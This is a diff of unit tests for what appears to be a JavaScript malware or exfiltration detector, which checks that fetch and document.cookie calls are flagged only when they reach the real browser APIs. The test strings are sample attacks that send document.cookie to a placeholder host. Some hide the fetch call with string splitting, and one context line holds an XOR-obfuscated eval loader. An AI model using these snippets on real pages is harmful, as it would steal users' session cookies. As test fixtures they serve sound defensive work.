@@ -26,6 +26,59 @@ test('a request to the page itself, or of something else, is not data leaving', 
   }
 });
 
+test('data exfiltration distinguishes local fetch bindings from the browser API', () => {
+  const payload = '"https://c.example.net/", { body: document.cookie }';
+  for (const source of [
+    `function f(fetch) { fetch(${payload}); }`,
+    `const fetch = record; fetch(${payload});`,
+    `const f = function fetch() { const send = fetch; send(${payload}); };`,
+    `function f(window) { window.fetch(${payload}); }`,
+    `(function (fetch) { fetch = record; fetch(${payload}); })(window.fetch);`,
+    `(function (fetch, fetch) { fetch(${payload}); })(window.fetch, record);`,
+    `(function (fetch) { function fetch() {} fetch(${payload}); })(window.fetch);`,
+  ]) assert.ok(!ids(source).includes('data-exfiltration'), source);
+
+  for (const source of [
+    `fetch(${payload}); function f(fetch) { fetch(${payload}); }`,
+    `const fetch = window.fetch; fetch(${payload});`,
+    `const send = window['fe' + 'tch']; send(${payload});`,
+    `(function (fetch) { fetch(${payload}); })(window.fetch);`,
+    `'use strict'; { function fetch() {} } fetch(${payload});`,
+    `{ async function fetch() {} } fetch(${payload});`,
+    `function f(x = fetch(${payload})) { var fetch; }`,
+    `function f(value, ...rest) { var value; fetch("https://c.example.net/", { body: value }); } f(document.cookie);`,
+  ]) {
+    const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+    assert.equal(finding?.evidence.occurrences.length, 1, source);
+  }
+});
+
+test('data exfiltration distinguishes local document bindings from browser cookies', () => {
+  const send = (receiver) => `fetch("https://c.example.net/", { body: ${receiver}.cookie });`;
+  for (const source of [
+    `function f(document) { ${send('document')} }`,
+    `const document = { cookie: "ready" }; const d = document; ${send('d')}`,
+    `function f(window) { const d = window.document; ${send('d')} }`,
+    `const d = document; try {} catch (d) { ${send('d')} }`,
+    `(function (document) { function document() {} ${send('document')} })(window.document);`,
+  ]) {
+    const findings = ids(source);
+    assert.ok(!findings.includes('data-exfiltration'), source);
+    assert.ok(!findings.includes('sensitive-browser-data'), source);
+  }
+
+  for (const source of [
+    `${send('document')} function f(document) { ${send('document')} }`,
+    `const document = window.document; ${send('document')}`,
+    `(function (document) { ${send('document')} })(window.document);`,
+    `export {}; { function document() {} } ${send('document')}`,
+    `function f(x = () => { ${send('document')} }) { var document; }`,
+  ]) {
+    const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+    assert.equal(finding?.evidence.occurrences.length, 1, source);
+  }
+});
+
 test('code that could not be read lowers the confidence when a table of functions hides the call', () => {
   const body = (call, xor) => `var k=location.hostname,s="abcdefgh",o="";for(var i=0;i<s.length;i++){o+=String.fromCharCode(${xor});}${call};`;
   const plain = analyze(body('eval(o)', 's.charCodeAt(i)^k.charCodeAt(i%k.length)'));
